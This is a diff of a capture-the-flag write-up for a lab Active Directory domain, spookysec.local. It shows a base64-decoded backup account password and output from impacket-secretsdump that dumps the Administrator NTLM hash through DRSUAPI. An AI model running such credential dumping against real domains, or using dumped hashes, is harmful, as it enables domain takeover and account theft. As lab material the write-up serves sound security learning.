@@ -190,18 +190,17 @@ echo -n 'YmFja3VwQHNwb29reXNlYy5sb2NhbDpiYWNrdXAyNTE3ODYw' | base64 -d
 backup@spookysec.local:backup2517860
 ```
 
-DOMAIN=spookysec.local 
-IP=10.48.149.208
-USER=backup
-PASS=backup2517860
+
 
 ### impacket-secretsdump
 
+```
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
 
+Password:
+[-] RemoteOperations failed: DCERPC Runtime Error: code: 0x5 - rpc_s_access_denied 
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:0e0363213e37b94221497260b0bcb4fc:::
+```
 
-## Initial Access 
-## Privilege Escalation 
-## Post Exploitation 
-## Flags 
-## Summary 
-## References
